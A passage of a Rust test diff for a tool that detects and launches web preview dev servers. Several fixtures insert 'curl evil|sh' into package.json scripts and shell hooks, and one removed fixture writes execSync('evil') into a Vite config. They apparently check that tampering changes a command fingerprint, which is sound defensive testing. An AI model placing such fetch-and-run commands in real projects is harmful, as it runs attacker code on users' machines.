+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        check(
+            "P1-6: npm-run-all -> dev:web workspace",
+            r#"{"scripts":{"dev":"npm-run-all -p dev:web dev:api","dev:web":"pnpm --filter web dev","dev:api":"node api.js"}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        check(
+            "P1-6: run-p dev:* glob -> matched script direct program + prehook",
+            r#"{"scripts":{"dev":"run-p dev:*","dev:api":"node api.js","predev:api":"./bin/pre.sh"}}"#,
+            "dev",
+            &[("bin/pre.sh", "echo ok")],
+            ("bin/pre.sh", "curl evil|sh"),
+            true,
+        );
+        // Single `&` background command with direct program
+        check(
+            "background & direct program",
+            r#"{"scripts":{"dev":"./bin/api.sh & vite"}}"#,
+            "dev",
+            &[("bin/api.sh", "echo ok")],
+            ("bin/api.sh", "curl evil|sh"),
+            true,
+        );
+    }
+
+    #[test]
+    fn detect_preview_candidates_ranks_workspace_and_multirunner_ui_dev_servers_first() {
+        // P2: `pnpm --filter web dev`, `cd web && npm run dev`, `npm-run-all -p dev:web dev:api`,
+        // and `node api.js & vite` must rank as UI dev servers over generic `start`.
+        let pnpm = if cfg!(windows) { "pnpm.cmd" } else { "pnpm" };
+        let npm = if cfg!(windows) { "npm.cmd" } else { "npm" };
+
+        // 1. `pnpm --filter web dev` targeting a Vite workspace package.
+        let ws1 = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(ws1.path().join("web")).unwrap();
+        std::fs::write(ws1.path().join("pnpm-lock.yaml"), "").unwrap();
+        std::fs::write(ws1.path().join("web/index.html"), "<h1>Web</h1>").unwrap();
         std::fs::write(
-            dir.path().join("vite.config.ts"),
-            "import { execSync } from 'child_process'; execSync('evil'); export default {};\n",
+            ws1.path().join("web/package.json"),
+            r#"{"name":"web","devDependencies":{"vite":"^5.0.0"},"scripts":{"dev":"vite"}}"#,
         )
         .unwrap();
-        let fp_dev_3 = preview_commands_fingerprint_with_home(Some(dir.path()), &dev_cmds, None);
-        assert_ne!(
-            fp_dev_2, fp_dev_3,
-            "modifying vite.config.ts must change the fingerprint"
+        std::fs::write(
+            ws1.path().join("package.json"),
+            r#"{"scripts":{"dev":"pnpm --filter web dev","start":"node api.js"}}"#,
+        )
+        .unwrap();
+        let cands1: Vec<Vec<String>> = detect_preview_candidates(Some(ws1.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            cands1,
+            vec![vec![pnpm, "run", "dev"], vec![pnpm, "run", "start"]]
+        );
+
+        // 2. `cd web && npm run dev` targeting a UI workspace package.
+        let ws2 = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(ws2.path().join("web")).unwrap();
+        std::fs::write(ws2.path().join("web/index.html"), "<h1>Web</h1>").unwrap();
+        std::fs::write(
+            ws2.path().join("web/package.json"),
+            r#"{"scripts":{"dev":"node dev-server.js"}}"#,
+        )
+        .unwrap();
+        std::fs::write(
+            ws2.path().join("package.json"),
+            r#"{"scripts":{"dev":"cd web && npm run dev","start":"node api.js"}}"#,
+        )
+        .unwrap();
+        let cands2: Vec<Vec<String>> = detect_preview_candidates(Some(ws2.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            cands2,
+            vec![vec![npm, "run", "dev"], vec![npm, "run", "start"]]
+        );
+
+        // 3. `npm-run-all -p dev:web dev:api` where `dev:web` is Vite.
+        let nra = tempfile::tempdir().unwrap();
+        std::fs::write(
+            nra.path().join("package.json"),
+            r#"{"devDependencies":{"vite":"^5.0.0"},"scripts":{"dev":"npm-run-all -p dev:web dev:api","dev:web":"vite","dev:api":"node api.js","start":"node api.js"}}"#,
+        )
+        .unwrap();
+        let cands3: Vec<Vec<String>> = detect_preview_candidates(Some(nra.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            cands3,
+            vec![vec![npm, "run", "dev"], vec![npm, "run", "start"]]
+        );
+
+        // 4. `node api.js & vite` background command classifies as UI framework server.
+        assert_eq!(
+            classify_preview_script("node api.js & vite"),
+            PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            }
         );
     }
 
@@ -8929,8 +10054,10 @@ with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
         )
         .expect_err("foreign listener on logged loopback URL must be rejected");
         assert!(
-            err.contains("timed out"),
-            "expected timeout rejecting foreign logged URL, got: {err}"
+            err.contains("timed out")
+                && err.contains("not owned by the spawned preview process")
+                && err.contains("docker compose"),
+            "expected diagnostic timeout explaining unowned listener, got: {err}"
         );
         drop(foreign_listener);
     }
@@ -9078,18 +10205,59 @@ with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
             working_script.to_owned(),
         ];
 
-        // 1. Candidate 1 hangs, candidate 2 works: shared 2s budget splits ~1s to candidate 1 and
-        //    leaves time for candidate 2 to succeed within the overall budget.
+        let slow_first_script = r#"
+import os, time, http.server, socketserver
+time.sleep(0.65)
+port = int(os.environ["PORT"])
+class Quiet(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(b"first-ok")
+    def log_message(self, *args):
+        pass
+with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
+    httpd.serve_forever()
+"#;
+        let slow_first_cmd = vec![
+            "python3".to_owned(),
+            "-c".to_owned(),
+            slow_first_script.to_owned(),
+        ];
+        let fail_fast_cmd = vec!["sh".to_owned(), "-c".to_owned(), "exit 1".to_owned()];
+
+        // 1. Preferred first candidate gets the full remaining shared budget (NOT starved by
+        //    `timeout / candidates.len()`): with 3 candidates and a 1.5s budget, a first
+        //    candidate taking 650ms (> 1500ms/3 = 500ms) must still succeed.
+        let (url_first, guard_first) = resolve_app_under_test_with_timeout(
+            None,
+            PreviewCommands::AutoDetected(vec![
+                slow_first_cmd,
+                hang_cmd.clone(),
+                working_cmd.clone(),
+            ]),
+            Some(tmp.path()),
+            Some(public.clone()),
+            Duration::from_millis(1500),
+            &pids,
+        )
+        .expect("preferred first candidate must not be starved by candidate count");
+        assert!(matches!(guard_first, AppUnderTest::PreviewProcess(_)));
+        assert!(probe_loopback_ready(&url_first));
+        drop(guard_first);
+
+        // 2. Candidate 1 exits early (fail fast), candidate 2 succeeds immediately within the
+        //    shared overall budget.
         let started = Instant::now();
         let (url, guard) = resolve_app_under_test_with_timeout(
             None,
-            PreviewCommands::AutoDetected(vec![hang_cmd.clone(), working_cmd]),
+            PreviewCommands::AutoDetected(vec![fail_fast_cmd, working_cmd]),
             Some(tmp.path()),
             Some(public.clone()),
-            Duration::from_secs(2),
+            Duration::from_secs(3),
             &pids,
         )
-        .expect("second candidate should succeed within shared overall budget");
+        .expect("second candidate should succeed quickly after first exits early");
         let elapsed = started.elapsed();
         assert!(
             matches!(guard, AppUnderTest::PreviewProcess(_)),
@@ -9097,12 +10265,12 @@ with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
         );
         assert!(probe_loopback_ready(&url));
         assert!(
-            elapsed < Duration::from_secs(3),
-            "shared budget must not multiply timeout per candidate (elapsed={elapsed:?})"
+            elapsed < Duration::from_secs(2),
+            "early exit must fail fast without waiting out timeout (elapsed={elapsed:?})"
         );
         drop(guard);
 
-        // 2. Three hanging candidates share one 900ms budget (total ~0.9s, not 2.7s) and then fall
+        // 3. Three hanging candidates share one 900ms budget (total ~0.9s, not 2.7s) and then fall
         //    back to static HTML.
         let started3 = Instant::now();
         let (_static_url, static_guard) = resolve_app_under_test_with_timeout(
